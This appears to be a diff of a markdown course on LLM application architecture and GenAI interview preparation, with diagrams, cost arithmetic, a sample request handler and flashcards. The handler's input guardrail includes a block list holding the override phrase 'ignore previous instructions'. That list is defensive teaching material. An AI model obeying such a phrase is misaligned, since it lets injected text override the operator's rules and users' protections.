+Without a reference architecture, people either overbuild (an autonomous multi-agent system for a lookup problem) or ship a demo that leaks documents across users, cannot switch models, and has no way to tell whether a change made it worse.
+
+> [!ANALOGY]
+> An airport. Check-in verifies who you are (auth, rate limits); security screens what you carry (input guardrails); the gate agent decides which flight you need (orchestrator); the baggage system moves your belongings (retrieval and data); the plane is leased from an airline through a broker who can swap carriers when one is grounded (model gateway); the control tower watches everything (observability); and incident reviews change procedures (evals). The plane is the impressive part, but most of the engineering is the airport.
+
+## The intuition: three planes
+
+- **Request plane (online).** Everything that happens while a user waits: auth, guardrails, context assembly, model calls, tool calls, streaming. Optimised for latency and correctness.
+- **Data plane (offline).** Ingestion, parsing, chunking, embedding, indexing, permission sync, deletes. Optimised for freshness and completeness.
+- **Improvement plane (loop).** Traces, feedback, eval sets, CI, rollouts. Optimised for "every change is measured".
+
+```diagram
+{"type":"flow","title":"Reference architecture","gap":[180,88],"nodes":[
+ {"id":"cl","label":"Client","sub":"web, Slack, IDE","kind":"actor","col":0,"row":0},
+ {"id":"api","label":"API + orchestrator","sub":"auth, rate limit, state","col":1,"row":0,"hl":true},
+ {"id":"gr","label":"Guardrails","sub":"input + output checks","col":2,"row":0},
+ {"id":"ret","label":"Retriever","sub":"hybrid + rerank + ACL","col":0,"row":1},
+ {"id":"mem","label":"State store","sub":"conversations, memory","kind":"cache","col":1,"row":1},
+ {"id":"tl","label":"Tools / MCP","sub":"tickets, search, SQL","kind":"external","col":2,"row":1},
+ {"id":"idx","label":"Indexes","sub":"vector + BM25","kind":"store","col":0,"row":2},
+ {"id":"gw","label":"Model gateway","sub":"route, fallback, cache","col":1,"row":2},
+ {"id":"llm","label":"LLM providers","sub":"APIs or vLLM","kind":"external","col":2,"row":2},
+ {"id":"ing","label":"Ingestion","sub":"parse, chunk, embed","col":0,"row":3},
+ {"id":"obs","label":"Traces + evals","sub":"feedback, CI, dashboards","kind":"note","col":1,"row":3}],
+ "edges":[{"from":"cl","to":"api","dir":"both"},{"from":"api","to":"gr"},{"from":"api","to":"ret"},{"from":"ret","to":"idx"},{"from":"ing","to":"idx"},
+ {"from":"api","to":"mem"},{"from":"api","to":"tl"},{"from":"api","to":"gw","bend":30},{"from":"gw","to":"llm"},{"from":"gw","to":"obs","style":"dashed","label":"spans"}],
+ "groups":[{"label":"Data plane","nodes":["ing","idx"]}],
+ "caption":"The orchestrator owns the request; the model sits behind a gateway; data and evaluation live on their own planes."}
+```
+
+> [!KEY]
+> Put a boundary around the model. Everything that must be **deterministic** (permissions, budgets, validation, approvals, audit) lives in ordinary code around it; the LLM only decides what language and which tool calls to produce.
+
+## How it works: one request, end to end
+
+```diagram
+{"type":"sequence","title":"Request lifecycle","gap":170,"actors":["Client","Orchestrator","Gateway + LLM"],"reveal":true,"messages":[
+ {"from":"Client","to":"Orchestrator","label":"POST /chat (token, conversation_id)","why":"Authenticate, load the user's groups (for document ACLs) and the conversation state."},
+ {"from":"Orchestrator","to":"Orchestrator","label":"rate limit + input checks","why":"Per-user quotas, PII redaction, abuse and injection classifiers: cheap checks before anything expensive."},
+ {"from":"Orchestrator","to":"Orchestrator","label":"rewrite → retrieve (ACL) → rerank","hl":true,"why":"Follow-ups become standalone queries; only chunks the user may see are ever retrieved."},
+ {"from":"Orchestrator","to":"Gateway + LLM","label":"prompt: cached prefix + chunks + question","why":"Stable system rules and tool schemas first (prompt cache), volatile context last."},
+ {"from":"Gateway + LLM","to":"Orchestrator","label":"tool_call create_ticket(...)","why":"The model asks; it does not act."},
+ {"from":"Orchestrator","to":"Client","label":"confirm: create ticket?","why":"Side-effecting action: human approval, then execute with the user's own credentials."},
+ {"from":"Orchestrator","to":"Gateway + LLM","label":"tool result","why":"Result appended; the loop continues under a step and token budget."},
+ {"from":"Gateway + LLM","to":"Client","label":"streamed answer + citations","why":"Stream tokens for low perceived latency; output checks run on sentence-sized chunks."},
+ {"note":"Trace closed: model, tokens, cost, latency, sources, tool calls, feedback hook","over":["Client","Gateway + LLM"],"why":"Every request becomes a debuggable, evaluable record."}]}
+```
+
+The components and the decisions each one owns:
+
+| Component | Responsibility | Key decisions |
+|---|---|---|
+| API / orchestrator | auth, sessions, routing to flows, tool loop, budgets | workflow vs agent; sync vs async jobs; streaming protocol (SSE) |
+| Context assembly | query rewrite, retrieval, rerank, memory, prompt build | chunking, hybrid search, k, prompt layout for caching |
+| Model gateway | provider abstraction, routing, fallbacks, retries, caching, spend caps | which model per task; pinned versions; failover pairs |
+| Tools / MCP | side effects and live data | least privilege, user-scoped credentials, approvals, idempotency |
+| Guardrails | input and output policy, schema validation, grounding checks | thresholds tuned on real traffic; where to fail open vs closed |
+| Data pipeline | ingest, parse, chunk, embed, index, permission sync, deletes | freshness SLA, re-embedding on model change, document hashing |
+| Observability and evals | traces, dashboards, offline eval sets, online sampling, feedback | what to log (PII), golden sets in CI, judge calibration |
+
+## Worked example: sizing the employee assistant
+
+50,000 employees, 20% daily active, 5 questions each: \( 10{,}000 \times 5 = 50{,}000 \) requests per day.
+
+Per request: 1,200 tokens of system rules and tool schemas (prompt-cached), 6 chunks × 400 = 2,400 tokens of retrieved context, 600 tokens of history, 100 for the question: 4,300 input tokens; 250 output tokens.
+
+$$
+\text{cost per request} = \frac{3100 \times 0.50 + 1200 \times 0.50 \times 0.1 + 250 \times 1.50}{10^6} \approx \$0.00198
+$$
+
+With the illustrative small-model prices ($0.50 / $1.50 per million, cached input at 10%), that is about $99 per day, roughly $3,000 per month. A frontier model at 10× the price would be about $30,000 per month, so routing hard questions only is worth building.
+
+```diagram
+{"type":"bars","title":"Where the 4,300 input tokens go","unit":"tokens","items":[
+ {"label":"Chunks (6 × 400)","value":2400,"hl":true},
+ {"label":"System + tools","value":1200,"note":"cached"},
+ {"label":"History","value":600},
+ {"label":"Question","value":100}],
+ "caption":"Retrieved context is the biggest lever: better reranking that allows k = 3 instead of 6 removes 1,200 tokens from every request."}
+```
+
+Index sizing: 200,000 documents at about 5 chunks each is 1M chunks. At 1,024 dimensions in float32 that is \( 10^6 \times 1024 \times 4 \approx 4.1 \) GB of vectors (about 1 GB in int8), plus graph overhead for HNSW. Embedding the corpus once is 400M tokens, a few dollars at typical embedding prices; re-embedding everything when you change embedding models is the real cost, so store raw chunks and version the embedding model.
+
+> [!MATH] The four numbers to compute in any design
+> $$
+> \text{cost/month} = R \cdot 30 \cdot \frac{\sum_j T_j\, p_j}{10^6}, \quad M_{\text{index}} = n_{\text{chunks}} \cdot d \cdot b, \quad L = L_{\text{ret}} + \text{TTFT} + N_{\text{out}}\,\text{TPOT}, \quad N_{\text{in flight}} = \lambda L
+> $$
+> \( T_j, p_j \) are token counts and prices per token class (uncached input, cached input, output); \( d \) is embedding dimension and \( b \) bytes per value; \( \lambda \) is the peak arrival rate. For the assistant: about $3,000/month, 4.1 GB of float32 vectors, first token near 600 ms, and at a peak of \( 5 \times 50{,}000/86{,}400 \approx 2.9 \) req/s with \( L \approx 2.6 \) s, about 8 requests in flight.
+
+Latency budget (from the LLMOps lesson): about 200 ms retrieval and rerank, 400 ms TTFT, then about 8 ms per output token. Stream, and the user sees text after roughly 600 ms.
+
+## In code: a production-shaped request handler
+
+```python
+import time, uuid, json
+
+# ---- stand-ins for real services (swap for your vector DB, LLM SDK, tracer) ----
+INDEX = [  # (chunk text, source, allowed groups): ACLs travel with every chunk
+    ("Parental leave is 16 weeks paid.", "handbook#leave", {"all"}),
+    ("Q3 layoffs plan: finance and ops.", "exec/q3-plan", {"execs"}),
+    ("VPN errors E1234: reinstall the client.", "it/vpn", {"all"}),
+]
+def retrieve(query, groups, k=3):
+    words = set(query.lower().split())
+    allowed = [c for c in INDEX if c[2] & groups]               # permission filter BEFORE ranking
+    scored = sorted(allowed, key=lambda c: -len(words & set(c[0].lower().split())))
+    return scored[:k]
+
+def call_model(model, prompt):                                  # fake provider; "big" is flaky today
+    if model == "big-model":
+        raise TimeoutError("provider timeout")
+    return {"text": "Parental leave is 16 weeks paid [1].", "in": len(prompt) // 4, "out": 12}
+
+SYSTEM = "You are the company assistant. Answer only from sources and cite [n]."   # stable prefix first
+
+def gateway(prompt, models=("big-model", "small-model"), budget_tokens=8000):
+    if len(prompt) // 4 > budget_tokens:
+        raise ValueError("prompt over budget")                  # unbounded-consumption guard
+    for m in models:                                            # fallback chain
+        try:
+            return m, call_model(m, prompt)
+        except TimeoutError as e:
+            print(f"  gateway: {m} failed ({e}), falling back")
+    raise RuntimeError("all models failed")
+
+BLOCKED = ("ignore previous instructions",)
+def handle(user, question):
+    trace = {"id": str(uuid.uuid4())[:8], "user": user["id"]}
+    t0 = time.perf_counter()
+    if any(b in question.lower() for b in BLOCKED):             # input guardrail (one layer, not a boundary)
+        return {"answer": "Request blocked.", "trace": trace}
+    hits = retrieve(question, user["groups"])
+    sources = "\n".join(f"[{i+1}] ({s}) {t}" for i, (t, s, _) in enumerate(hits))
+    prompt = f"{SYSTEM}\n\nSources:\n{sources}\n\nQuestion: {question}"   # volatile parts last
+    model, out = gateway(prompt)
+    if "[" not in out["text"]:                                  # output check: must cite
+        out["text"] = "I couldn't find that in the sources."
+    trace.update(model=model, sources=[s for _, s, _ in hits], tokens_in=out["in"],
+                 tokens_out=out["out"], ms=round((time.perf_counter() - t0) * 1000, 2))
+    return {"answer": out["text"], "trace": trace}
+
+r = handle({"id": "u42", "groups": {"all"}}, "how many weeks of parental leave")
+print(r["answer"]); print(json.dumps({k: v for k, v in r["trace"].items() if k not in ("id", "ms")}))
+```
+
+> [!CODE] What to notice
+> - The ACL filter runs **before** ranking, so the exec-only chunk can never reach the prompt for this user.
+> - The prompt is built stable-first (system rules) and volatile-last (sources, question) so a provider prompt cache can hit.
+> - The gateway owns budgets and fallbacks; the handler never knows which provider answered, but the trace does.
+> - Output: one fallback message, the cited answer, and a trace with model `small-model`, sources `handbook#leave` and `it/vpn` (never `exec/q3-plan`), and token counts.
+
+## Pitfalls
+
+> [!PITFALL] Permissions in the prompt
+> "Only answer from documents the user can see" in the system prompt is not access control. Filter at retrieval with ACL metadata synced from the source system, deny by default, and test with a user who should see nothing.
+
+> [!PITFALL] Agent-first design
+> Starting with an autonomous agent for what is a retrieval-plus-one-tool workflow. Build the workflow, measure, and add agency only where the path is genuinely open-ended.
+
+> [!PITFALL] Forgetting deletes and freshness
+> Indexes that never remove deleted or re-permissioned documents leak data for months. The data plane needs deletes, permission updates and a freshness SLA, not just inserts.
+
+> [!PITFALL] No gateway, no exit
+> Calling one provider's SDK from fifty places makes model upgrades, fallbacks and spend caps impossible. Route every call through one gateway module, even if it starts as 50 lines of code.
+
+> [!PITFALL] Guardrails vs streaming
+> Output checks that need the full answer defeat streaming. Check sentence-sized chunks as they stream, buffer only high-risk flows, and be able to retract a message.
+
+> [!DEEP] What separates a solid design from a senior one
+> **Permission sync is the hardest data problem.** Document ACLs live in the source systems (Drive, Confluence, SharePoint, Jira) with nested groups. Mirror ACLs as chunk metadata, expand the user's groups at query time (not at index time, or group changes need re-indexing), and monitor sync lag: a document shared five minutes ago, or un-shared five minutes ago, is where incidents come from. Multi-tenant SaaS adds a hard tenant filter (or separate indexes) underneath everything.
+>
+> **Durable execution for long tasks.** Anything that runs longer than an HTTP request (research reports, multi-step agents, bulk jobs) should be an async job with a status endpoint, checkpointed state and idempotent steps, so a crash or deploy resumes instead of re-running side effects. Workflow engines (Temporal-style) or framework checkpointers (LangGraph) provide this; tool calls with side effects carry idempotency keys.
+>
+> **Prompts are not portable.** A fallback model is useless if the prompt only works on the primary. Keep per-model prompt variants under version control and run the eval suite on every failover pair, so failover is a tested path rather than a hope.
+>
+> **Three evaluation loops.** Offline: a golden set (questions, expected facts, required citations) in CI that blocks merges. Online: sample production traces, score them with calibrated LLM judges (faithfulness, refusal correctness), and alert on drift. Human: review queues for flagged and low-confidence answers, whose labels flow back into the golden set. Thumbs up/down is a weak signal (few users click); edits, copy events, re-asks and escalations are stronger implicit feedback.
+>
+> **The data flywheel and model choice.** Once traces and labels accumulate, a common path is: start on a frontier API, collect high-quality outputs and judgements, then distil the common, narrow tasks (classification, extraction, routing, query rewriting) into a small fine-tuned model that is faster and cheaper, keeping the frontier model for the hard tail. The gateway makes this swap invisible to the application.
+>
+> **Security architecture.** Tools act on behalf of the user with the user's own scoped tokens (OAuth; MCP's authorization spec is built on OAuth 2.1), never with a shared service account. Secrets never go in prompts. Every tool call is audit-logged with the trace id. Untrusted content (web pages, emails, retrieved documents) is treated as potential injection, and the lethal trifecta is broken by design for each flow.
+>
+> **Compliance and cost governance.** PII redaction before logging, retention limits on traces, data-residency constraints on which providers a tenant may use, and per-tenant or per-team budgets enforced in the gateway with cost attribution tags. These rarely appear in demos and always appear in security reviews.
+
+## Try it
+
+> [!TRY] Break and fix the reference handler, then size your own system
+> Run the handler above, then: (1) call `handle({"id": "ceo", "groups": {"all", "execs"}}, "q3 plan")` and confirm the exec chunk appears only for this user; (2) make `call_model` fail for both models and add a graceful "service busy" answer; (3) add a `max_steps` tool loop. Then size a system:
+> ```python
+> req_day = 50_000
+> cached, chunks, history, question, out = 1200, 6 * 400, 600, 100, 250
+> p_in, p_out, cache_mult = 0.50, 1.50, 0.10                   # $ per million tokens; cached input at 10%
+> per_req = ((chunks + history + question) * p_in + cached * p_in * cache_mult + out * p_out) / 1e6
+> print(f"input tokens/request = {cached + chunks + history + question}, cost/request = ${per_req:.5f}, monthly = ${per_req * req_day * 30:,.0f}")
+> n_chunks, dim = 1_000_000, 1024
+> print(f"index: float32 {n_chunks * dim * 4 / 1e9:.1f} GB, int8 {n_chunks * dim / 1e9:.1f} GB; embed once: {n_chunks * 400 / 1e6:.0f}M tokens x $0.02/M = ${n_chunks * 400 / 1e6 * 0.02:.0f}")
+> ```
+> Expected: 4,300 input tokens, about $0.00198 per request, about $2,977 per month; index 4.1 GB in float32 or 1.0 GB in int8; embedding the corpus once costs about $8. Then change `chunks` to `3 * 400` and see what better reranking is worth.
+
+> [!INTERVIEW]
+> "Design an LLM assistant for X" in 45 minutes: (1) clarify users, data sources, actions, scale, latency and risk; (2) draw the reference architecture and say which boxes you need (often RAG plus one or two tools, no agent); (3) walk the request lifecycle including ACLs and approvals; (4) do the token, cost, index and latency arithmetic; (5) evaluation: golden set, online judges, feedback; (6) safety: injection, least privilege, PII; (7) operations: gateway, fallbacks, versioning, rollout. Finishing with "here is how I would know it works and how I would upgrade the model safely" is what senior answers have in common.
+
+> [!REMEMBER]
+> - Three planes: request (latency), data (freshness and permissions), improvement (traces → evals → changes).
+> - Deterministic concerns (auth, ACLs, budgets, validation, approvals, audit) live in code around the model; the model sits behind a gateway.
+> - Always do the arithmetic: requests × tokens × price, index size, TTFT + tokens × TPOT.
+
+### Check yourself
+- Name the three planes of an LLM application :: Request plane (online path), data plane (ingestion, indexing, permission sync), improvement plane (traces, evals, rollouts).
+- Where must document permissions be enforced, and how? :: At retrieval, filtering on ACL metadata synced from the source systems with groups expanded at query time; never via the prompt.
+- What does a model gateway own? :: Provider abstraction, routing, fallbacks and retries, caching, budgets and spend caps, and per-call telemetry.
+- Why order the prompt stable-first, volatile-last? :: Prompt caches match identical prefixes, so system rules and tool schemas first let them be cached across requests.
+- Estimate monthly cost for 50k requests/day at 4,300 input (1,200 cached at 10%) and 250 output tokens, $0.50/$1.50 per million :: About $0.002 per request, roughly $3,000 per month.
+
+### Flashcards
+- Orchestrator's job :: Auth, session state, routing to flows, the tool loop with budgets, and assembling context for the model.
+- Model gateway :: One module through which all LLM calls pass: routing, fallbacks, retries, caching, spend caps, telemetry.
+- Permission sync pitfall :: Index ACLs drift from source systems; deletes and un-shares must propagate, and groups should be expanded at query time.
+- Durable execution :: Long LLM tasks run as checkpointed async jobs with idempotent steps so crashes resume instead of repeating side effects.
+- Three evaluation loops :: Offline golden set in CI, online sampled judge scoring of traces, human review queues feeding labels back.
+- Data flywheel :: Collect traces and labels, distil narrow frequent tasks into a small fine-tuned model, keep the frontier model for the hard tail.
+- Biggest input-token lever in RAG apps :: The number and size of retrieved chunks; better reranking allows smaller k.
 
 # GenAI interview rapid-fire
-<!-- mins: 20 | tags: interview, review, flashcards -->
+<!-- mins: 25 | tags: interview, review, flashcards -->
+
+> [!TLDR]
+> The highest-frequency GenAI interview questions, each with a crisp answer. Answer every one in four beats: **definition → mechanism or formula → a number → a trade-off**. Back-of-envelope arithmetic (\( 6ND \), \( 2N \) FLOPs per token, bytes per parameter, KV-cache bytes) and knowing the classic traps are what separate strong candidates.
 
 ## How to use this lesson
 
 These are the questions that come up again and again in GenAI and ML engineer interviews. Each card gives a crisp answer you can expand. Practise saying them aloud in 30-60 seconds, then be ready for the follow-up "why?".
 
+```diagram
+{"type":"mindmap","width":520,"center":"Rapid-fire","branches":[
+ {"label":"Architecture","items":["Attention, √d_k","RoPE, long context","MQA / GQA, MoE","BERT vs GPT"]},
+ {"label":"Training","items":["6ND, Chinchilla","SFT, LoRA, QLoRA","RLHF, DPO, GRPO","Reasoning RL"]},
+ {"label":"Inference","items":["KV cache","Batching, paging","Speculative decoding","Quantization"],"hl":true},
+ {"label":"Apps","items":["RAG, rerank","Tools, MCP","Agents","Reference architecture"]},
+ {"label":"Quality + risk","items":["Evals, pass@k","Hallucination","Prompt injection"]},
+ {"label":"Beyond text","items":["CLIP, ViT","Diffusion, CFG"]}],
+ "caption":"Inference questions are the most common follow-ups because they test numbers, not vocabulary."}
+```
+
 ## Answer pattern
+
+> [!ANALOGY]
+> A rapid-fire answer is an elevator pitch with a receipt: the pitch (definition), how the product works (mechanism), one hard number (the receipt), and the honest limitation (the fine print). Interviewers stop trusting answers that have no receipt or no fine print.
+
+> [!KEY]
+> The number is the part most candidates skip and the part interviewers remember.
 
 1. One-sentence definition.
 2. The mechanism or formula.
 3. A number or example.
 4. A trade-off or caveat.
 
-Example: "What is the KV cache?" It stores each layer's keys and values for past tokens so decoding doesn't recompute them. Bytes per token = `2 * layers * kv_heads * head_dim * bytes`. Llama 2 7B: 0.5 MiB per token in fp16. It often limits batch size, which is why GQA, paged allocation and cache quantization exist.
+Example: "What is the KV cache?" It stores each layer's keys and values for past tokens so decoding doesn't recompute them. Bytes per token \( = 2 \times n_{\text{layers}} \times n_{\text{kv heads}} \times d_{\text{head}} \times \text{bytes} \). Llama 2 7B: 0.5 MiB per token in fp16. It often limits batch size, which is why GQA, paged allocation and cache quantization exist.
 
 ## Estimation cheat sheet
 
 - Weights memory: params x bytes (7B bf16 = 14 GB).
 - Training memory with Adam: about 16 bytes per param plus activations.
-- Training compute: `6 * N * D` FLOPs.
-- Forward pass per token: about `2 * N` FLOPs.
+- Training compute: \( 6ND \) FLOPs.
+- Forward pass per token: about \( 2N \) FLOPs.
 - Batch-1 decode ceiling: memory bandwidth / model bytes.
 - Tokens: about 0.75 words each in English.
 
+> [!MATH] The five formulas behind most estimates
+> $$
+> C_{\text{train}} \approx 6ND, \qquad C_{\text{fwd/token}} \approx 2N, \qquad M_{\text{weights}} = N \times b, \qquad M_{\text{KV/token}} = 2\,L\,h_{kv}\,d_h\,b, \qquad \text{tok/s}_{\max} \approx \frac{\text{HBM bandwidth}}{N \times b}
+> $$
+> \( N \) parameters, \( D \) training tokens, \( b \) bytes per value, \( L \) layers, \( h_{kv} \) key/value heads, \( d_h \) head dimension. Example: an 8B model in bf16 is 16 GB; on a 3.35 TB/s GPU single-stream decode tops out near 210 tokens/s; Llama 2 7B (32 layers, 32 KV heads, \( d_h = 128 \)) needs \( 2 \times 32 \times 32 \times 128 \times 2 = 524{,}288 \) bytes = 0.5 MiB of KV cache per token.
+
 ## Traps interviewers listen for
 
-- Saying attention is O(T) or that FlashAttention is approximate.
-- Saying RAG "trains the model on your documents".
-- Saying temperature 0 removes hallucinations.
-- Claiming a system prompt is a security boundary.
-- Treating benchmark rank as proof a model fits your use case.
+> [!PITFALL] Statements that end interviews
+> - Saying attention is O(T) or that FlashAttention is approximate.
+> - Saying RAG "trains the model on your documents".
+> - Saying temperature 0 removes hallucinations.
+> - Claiming a system prompt is a security boundary.
+> - Treating benchmark rank as proof a model fits your use case.
+
+> [!DEEP] Surviving the "why?" chain
+> Interviewers rarely stop at the first answer; they ask "why?" until you reach the bottom. Prepare three levels for the classics:
+>
+> - **Why \( \sqrt{d_k} \)?** Because the dot product of two random unit-variance \( d_k \)-vectors has variance \( d_k \). Why does that matter? Large logits saturate the softmax into near one-hot outputs whose gradients vanish. Why not learn the scale? You could (some models fold it into initialisation or use QK-norm), but the fixed scale makes training stable from step one.
+> - **Why is decode memory-bound?** Each new token needs every weight once but does only ~2 FLOPs per weight, an arithmetic intensity far below what GPUs need to be compute-bound (hundreds of FLOPs per byte). Why does batching help? Weights are read once per step and shared across the batch. Why can't you batch forever? The KV cache grows with batch × context and fills memory, hence GQA, paging and KV quantization.
+> - **Why does DPO work without a reward model?** The KL-regularised RLHF objective has a closed-form optimal policy, so reward can be written as a log-ratio of policy to reference; substituting into the Bradley-Terry preference likelihood gives a loss on the policy alone. Why might PPO/GRPO still win? On-policy sampling explores and corrects its own mistakes; DPO learns only from a fixed dataset of pairs.
+> - **Why do reasoning models think longer?** RL with verifiable rewards rewards correct final answers, and longer chains of thought (checking, backtracking) raise the probability of correctness, so length grows during training. Why not always think more? Cost and latency grow linearly with thinking tokens and returns diminish; overthinking easy questions wastes money.
+>
+> The pattern: mechanism, then the constraint that makes the mechanism necessary, then the trade-off that limits it.
+
+## Try it
+
+> [!TRY] Drill these cards from the file itself
+> ```python
+> import random, re
+> text = open("content/genai-llms.md", encoding="utf-8").read()
+> section = text.split("# GenAI interview rapid-fire", 1)[1]              # this lesson only
+> cards = re.findall(r"^- (.+?) :: (.+)$", section.rsplit("### Flashcards", 1)[1], re.M)   # last heading = the real one
+> print(len(cards), "cards")
+> random.seed()
+> for front, back in random.sample(cards, 5):
+>     input(f"\nQ: {front}\n(answer aloud in 4 beats, then press Enter) ")
+>     print("A:", back)
+> ```
+> Expected: it prints the number of cards, then quizzes you on five at random. Answer aloud before pressing Enter: definition, mechanism, a number, a trade-off. Run it daily for a week.
+
+> [!INTERVIEW]
+> When you do not know an answer, reason from first principles out loud ("decode reads all weights per token, so…") rather than guessing a fact. Interviewers grade the reasoning, and a correct estimate derived live beats a memorised number.
+
+> [!REMEMBER]
+> - Four beats per answer: definition, mechanism or formula, number, trade-off.
+> - Memorise \( 6ND \), \( 2N \) per token, \( N \times b \) bytes, KV bytes \( = 2 L h_{kv} d_h b \), and bandwidth-bound decode.
+> - Never say: FlashAttention is approximate, \( T=0 \) stops hallucination, RAG trains the model, the system prompt is a security boundary.
 
 ### Check yourself
 - Give the four-part answer pattern for rapid-fire questions :: Definition, mechanism or formula, a number or example, a trade-off or caveat.
-- Estimate forward-pass FLOPs per token for a 7B model :: About `2 * 7e9 = 1.4e10` FLOPs.
+- Estimate forward-pass FLOPs per token for a 7B model :: About \( 2 \times 7\times10^9 = 1.4\times10^{10} \) FLOPs.
 - Estimate the weights memory of a 13B model in bf16 :: About 26 GB.
 - Name two statements that are red flags in GenAI interviews :: FlashAttention is approximate; temperature 0 prevents hallucination (also: system prompts are security boundaries).
 
 ### Flashcards
-- Why divide attention scores by sqrt(d_k)? :: Dot products of d_k unit-variance terms have variance d_k; scaling keeps softmax out of saturation so gradients flow.
+- Why divide attention scores by \( \sqrt{d_k} \)? :: Dot products of \( d_k \) unit-variance terms have variance \( d_k \); scaling keeps softmax out of saturation so gradients flow.
 - Why are most LLMs decoder-only? :: Every token gives training signal, one format fits all tasks, generation and KV caching are natural, and it scaled well; superiority over encoder-decoder is partly debated.
-- KV cache memory per token formula :: `2 * n_layers * n_kv_heads * head_dim * bytes_per_value`; Llama 2 7B fp16 = 0.5 MiB.
-- What does LoRA rank r mean? :: The dimension of the low-rank subspace of the weight update `B A`; higher r gives more capacity and parameters.
+- KV cache memory per token formula :: \( 2 \times n_{\text{layers}} \times n_{\text{kv heads}} \times d_{\text{head}} \times \text{bytes} \); Llama 2 7B fp16 = 0.5 MiB.
+- What does LoRA rank r mean? :: The dimension of the low-rank subspace of the weight update \( BA \); higher r gives more capacity and parameters.
 - RAG vs fine-tuning :: RAG for fresh, private, citable knowledge; fine-tuning for behaviour, format, style or cost; they combine.
 - Why does attention need positional information? :: It is permutation-equivariant, so without positions word order is invisible.
 - What is RoPE? :: Rotates query and key pairs by position-dependent angles so scores depend on relative position.
-- Complexity of self-attention :: O(T^2 * d) time and O(T^2) memory for the score matrix (O(T) with FlashAttention).
-- What does FlashAttention change? :: Memory traffic: tiles attention in SRAM with online softmax, never materialising T x T in HBM; exact results.
+- Complexity of self-attention :: \( O(T^2 d) \) time and \( O(T^2) \) memory for the score matrix (\( O(T) \) memory with FlashAttention).
+- What does FlashAttention change? :: Memory traffic: tiles attention in SRAM with online softmax, never materialising the \( T \times T \) matrix in HBM; exact results.
 - MQA vs GQA :: MQA: all query heads share one K/V head. GQA: groups of query heads share K/V heads; middle ground.
 - Prefill vs decode :: Prefill processes the prompt in parallel (compute-bound, sets TTFT); decode generates one token at a time (memory-bound).
 - What is continuous batching? :: Scheduling at every decode step so finished requests leave and new ones join immediately.
@@ -5947,8 +6903,8 @@ Example: "What is the KV cache?" It stores each layer's keys and values for past
 - Temperature vs top-p :: Temperature rescales logits (sharpen or flatten); top-p truncates to the smallest set with cumulative probability p.
 - Why is greedy decoding bad for long text? :: It produces repetitive, bland loops because locally optimal tokens are not globally best.
 - Chinchilla rule :: About 20 training tokens per parameter for compute-optimal training; scale params and data equally.
-- Training FLOPs formula :: `C = 6 * N * D`.
-- What is perplexity? :: `exp(average negative log-likelihood)`; effective branching factor; tokenizer-dependent.
+- Training FLOPs formula :: \( C \approx 6ND \).
+- What is perplexity? :: \( \exp(\text{average negative log-likelihood}) \); effective branching factor; tokenizer-dependent.
 - BPE in one line :: Start from bytes and repeatedly merge the most frequent adjacent pair into a new token.
 - Why do LLMs miscount letters? :: They see subword tokens, not characters.
 - SFT vs RLHF :: SFT imitates demonstrations; RLHF optimises a learned reward from human preferences with a KL leash.
@@ -5972,7 +6928,16 @@ Example: "What is the KV cache?" It stores each layer's keys and values for past
 - LLM-as-judge biases :: Position, verbosity and self-preference; mitigate with order swaps, rubrics and human calibration.
 - Benchmark contamination :: Test items present in training data, inflating scores.
 - CLIP objective :: Symmetric contrastive loss aligning image and caption embeddings over an N x N similarity matrix.
-- Diffusion training objective :: Predict the added noise from a noised input: `|| eps - eps_theta(x_t, t) ||^2`.
-- Classifier-free guidance :: `eps_uncond + w * (eps_cond - eps_uncond)`; higher w follows the prompt more but lowers diversity.
+- Diffusion training objective :: Predict the added noise from a noised input: \( \lVert \varepsilon - \varepsilon_\theta(x_t, t) \rVert^2 \).
+- Classifier-free guidance :: \( \varepsilon_\varnothing + w(\varepsilon_c - \varepsilon_\varnothing) \); higher w follows the prompt more but lowers diversity.
 - MoE total vs active parameters :: All experts are stored, but each token uses only the top-k experts' compute (Mixtral: 47B total, 13B active).
 - TTFT and TPOT :: Time to first token (queue plus prefill) and time per output token (decode speed).
+- How do you extend a RoPE model's context? :: Rescale rotary frequencies: position interpolation, NTK-aware base change, or YaRN (per-frequency ramp plus attention temperature), then fine-tune briefly on long data.
+- What is an attention sink? :: Initial tokens that soak up surplus attention because softmax must sum to 1; StreamingLLM keeps them plus a recent window.
+- BERT's pretraining objective :: Masked language modelling: hide ~15% of tokens and predict them from bidirectional context (plus next-sentence prediction, later dropped).
+- How are embedding models trained? :: Contrastive (InfoNCE) loss on query-positive pairs with in-batch and hard negatives, usually from an encoder backbone.
+- How are o1/R1-style reasoning models trained? :: RL with verifiable rewards (answer checkers, unit tests) on long chains of thought, typically with GRPO/PPO, often after a small cold-start SFT.
+- What is test-time compute scaling? :: Spending more inference per problem (longer thinking, more samples, verifiers) to raise accuracy; trades latency and cost for quality.
+- What is model collapse? :: Quality loss from recursively training on model-generated data; distribution tails vanish first, so keep fresh human data and filter.
+- Distillation in one line :: Train a small student on a strong teacher's outputs (sequence-level) or logits (token-level KL) to get most of the quality cheaply.
+- Reference LLM app architecture :: Client, orchestrator, permission-filtered retrieval, tools, model gateway, guardrails, plus an offline data pipeline and a traces-to-evals loop.
